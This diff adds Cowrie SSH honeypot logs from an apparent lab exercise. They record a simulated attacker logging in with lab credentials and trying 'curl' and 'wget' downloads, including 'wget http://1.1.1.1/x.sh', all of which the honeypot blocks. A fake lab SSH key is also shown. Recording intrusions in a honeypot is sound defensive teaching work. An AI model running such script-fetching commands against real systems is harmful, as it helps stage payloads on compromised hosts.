@@ -1,0 +1,64 @@
+122 12:01:05.335 192.168.239.1 c9ba98f0954e session.connect  protocol='ssh' dst_port=2222
+123 12:01:05.335 192.168.239.1 c9ba98f0954e client.version  version='SSH-2.0-OpenSSH_10.5' protocol='ssh' dst_port=2222
+125 12:01:07.028 192.168.239.1 c9ba98f0954e session.closed  protocol='ssh' dst_port=2222
+126 12:02:03.726 192.168.239.10 74cc06546da7 session.connect  protocol='ssh' dst_port=2222
+127 12:02:03.728 192.168.239.10 74cc06546da7 client.version  version='SSH-2.0-OpenSSH_9.6p1 Ubuntu-3ubuntu13.20' protocol='ssh' dst_port=2222
+129 12:02:06.754 192.168.239.10 74cc06546da7 login.success  username='labuser' password='LabOnly-2026' protocol='ssh' dst_port=2222
+133 12:02:09.873 192.168.239.10 74cc06546da7 command.input  input='wget http://example.com' protocol='ssh' dst_port=2222
+134 12:02:21.949 192.168.239.10 74cc06546da7 command.input  input='curl http://1.1.1.1' protocol='ssh' dst_port=2222
+135 12:02:22.264 192.168.239.10 74cc06546da7 session.file_download.failed  protocol='ssh' dst_port=2222
+136 12:02:34.129 192.168.239.10 74cc06546da7 command.input  input='wget http://1.1.1.1/x.sh' protocol='ssh' dst_port=2222
+137 12:02:34.438 192.168.239.10 74cc06546da7 session.file_download.failed  protocol='ssh' dst_port=2222
+138 12:02:46.295 192.168.239.10 74cc06546da7 command.input  input='exit' protocol='ssh' dst_port=2222
+139 12:02:46.299 192.168.239.10 74cc06546da7 log.closed  protocol='ssh' dst_port=2222
+140 12:02:46.304 192.168.239.10 74cc06546da7 session.closed  protocol='ssh' dst_port=2222
+141 12:02:46.328 192.168.239.10 ae0125856f08 session.connect  protocol='ssh' dst_port=2222
+142 12:02:46.330 192.168.239.10 ae0125856f08 client.version  version='SSH-2.0-OpenSSH_9.6p1 Ubuntu-3ubuntu13.20' protocol='ssh' dst_port=2222
+144 12:02:49.359 192.168.239.10 ae0125856f08 login.success  username='labuser' password='LabOnly-2026' protocol='ssh' dst_port=2222
+145 12:02:53.414 192.168.239.10 ae0125856f08 session.closed  protocol='ssh' dst_port=2222
+207:2026-12-14T12:02:03.726642Z [ssh,74cc06546da7,192.168.239.10] New connection: 192.168.239.10:57448 (192.168.239.20:2222) [session: 74cc06546da7]
+209:2026-12-14T12:02:03.730123Z [ssh,74cc06546da7,192.168.239.10] SSH client hassh fingerprint: aae6b9604f6f3356543709a376d7f657
+210:2026-12-14T12:02:06.754466Z [ssh,74cc06546da7,192.168.239.10] login attempt [labuser/LabOnly-2026] succeeded
+211:2026-12-14T12:02:06.754605Z [HoneyPotSSHTransport,17,192.168.239.10] Initialized emulated server as architecture: linux-x64-lsb
+212:2026-12-14T12:02:06.756916Z [HoneyPotSSHTransport,17,192.168.239.10] channel open
+213:2026-12-14T12:02:06.759368Z [SSHChannel session (0) on SSHService b'ssh-connection' on HoneyPotSSHTransport,17,192.168.239.10] Handling pty request: b'' (0, 0, 0, 0)
+214:2026-12-14T12:02:06.850175Z [ssh,74cc06546da7,192.168.239.10] Terminal Size: 0 0
+215:2026-12-14T12:02:06.850887Z [ssh,74cc06546da7,192.168.239.10] request_env: LANG=en_US.UTF-8
+216:2026-12-14T12:02:06.851084Z [SSHChannel session (0) on SSHService b'ssh-connection' on HoneyPotSSHTransport,17,192.168.239.10] requesting shell
+217:2026-12-14T12:02:09.873946Z [ssh,74cc06546da7,192.168.239.10] CMD: wget http://example.com
+218:2026-12-14T12:02:09.877533Z [HoneyPotSSHTransport,17,192.168.239.10] Command found: wget http://example.com
+219:2026-12-14T12:02:09.879392Z [HoneyPotSSHTransport,17,192.168.239.10] b'/etc/resolv.conf' changed, reparsing
+220:2026-12-14T12:02:09.879593Z [HoneyPotSSHTransport,17,192.168.239.10] Resolver added ('127.0.0.53', 53) to server list
+221:2026-12-14T12:02:09.887677Z [HoneyPotSSHTransport,17,192.168.239.10] DNSDatagramProtocol starting on 7280
+222:2026-12-14T12:02:09.887974Z [HoneyPotSSHTransport,17,192.168.239.10] Starting protocol <twisted.names.dns.DNSDatagramProtocol object at 0x781c96ac9f70>
+223:2026-12-14T12:02:09.889532Z [DNSDatagramProtocol (UDP)] DNS lookup failed for 'example.com': <Message id=5836 rCode=2 maxSize=0 flags=answer,auth,recDes,recAv queries=[Query(b'example.com', 1, 1)]
+224:2026-12-14T12:02:09.890250Z [DNSDatagramProtocol (UDP)] Attempt to access blocked network address
+225:2026-12-14T12:02:09.891601Z [-] (UDP Port 7280 Closed)
+226:2026-12-14T12:02:09.891738Z [-] Stopping protocol <twisted.names.dns.DNSDatagramProtocol object at 0x781c96ac9f70>
+227:2026-12-14T12:02:21.949625Z [ssh,74cc06546da7,192.168.239.10] CMD: curl http://1.1.1.1
+228:2026-12-14T12:02:21.952830Z [HoneyPotSSHTransport,17,192.168.239.10] Command found: curl http://1.1.1.1
+229:2026-12-14T12:02:21.962439Z [twisted.web.client._HTTP11ClientFactory#info] Starting factory _HTTP11ClientFactory(<function HTTPConnectionPool._newConnection.<locals>.quiescentCallback at 0x781c974
+230:2026-12-14T12:02:21.963431Z [twisted.web.client._HTTP11ClientFactory#info] Stopping factory _HTTP11ClientFactory(<function HTTPConnectionPool._newConnection.<locals>.quiescentCallback at 0x781c974
+231:2026-12-14T12:02:22.264483Z [ssh,74cc06546da7,192.168.239.10] Attempt to download file(s) from URL (http://1.1.1.1) failed
+232:2026-12-14T12:02:22.264616Z [cowrie.commands.curl.Command_curl#critical] Unhandled curl error
+242:2026-12-14T12:02:34.130189Z [ssh,74cc06546da7,192.168.239.10] CMD: wget http://1.1.1.1/x.sh
+243:2026-12-14T12:02:34.133512Z [HoneyPotSSHTransport,17,192.168.239.10] Command found: wget http://1.1.1.1/x.sh
+244:2026-12-14T12:02:34.136427Z [twisted.web.client._HTTP11ClientFactory#info] Starting factory _HTTP11ClientFactory(<function HTTPConnectionPool._newConnection.<locals>.quiescentCallback at 0x781c957
+245:2026-12-14T12:02:34.136932Z [twisted.web.client._HTTP11ClientFactory#info] Stopping factory _HTTP11ClientFactory(<function HTTPConnectionPool._newConnection.<locals>.quiescentCallback at 0x781c957
+246:2026-12-14T12:02:34.438248Z [ssh,74cc06546da7,192.168.239.10] Attempt to download file(s) from URL (http://1.1.1.1/x.sh) failed
+247:2026-12-14T12:02:34.438413Z [cowrie.commands.wget.Command_wget#critical] Unhandled wget error
+257:2026-12-14T12:02:46.296217Z [ssh,74cc06546da7,192.168.239.10] CMD: exit
+258:2026-12-14T12:02:46.298464Z [HoneyPotSSHTransport,17,192.168.239.10] Command found: exit 
+259:2026-12-14T12:02:46.298813Z [HoneyPotSSHTransport,17,192.168.239.10] exitCode: 1
+260:2026-12-14T12:02:46.299645Z [ssh,74cc06546da7,192.168.239.10] Closing TTY Log: var/lib/cowrie/tty/3c44e3ecf8c338a5cff9f768d0cc9b8b518180f881d42c740ac7cf0475b2c543 after 39448 milliseconds
+261:2026-12-14T12:02:46.299744Z [HoneyPotSSHTransport,17,192.168.239.10] sending close 0
+262:2026-12-14T12:02:46.302651Z [HoneyPotSSHTransport,17,192.168.239.10] remote close
+263:2026-12-14T12:02:46.303061Z [HoneyPotSSHTransport,17,192.168.239.10] Got remote error, code 11 reason: b'disconnected by user'
+264:2026-12-14T12:02:46.304157Z [HoneyPotSSHTransport,17,192.168.239.10] avatar labuser logging out
+265:2026-12-14T12:02:46.304280Z [HoneyPotSSHTransport,17,192.168.239.10] connection lost
+### 3.5
+total 12
+drwxr-x--- 2 cowrie cowrie 4096 Dec 14 12:02 .
+drwxr-x--- 4 cowrie cowrie 4096 Nov 10 13:46 ..
+-rw-r--r-- 1 cowrie cowrie   70 Dec 14 11:58 f03e36aab0cfe7b032621bd9488b434a049fd1c87cd6be6ed837cf012afed553
+ssh-ed25519 AAAA-LAB-FAKE-KEY-KHONG-PHAI-KHOA-THAT lab-attacker@nt140
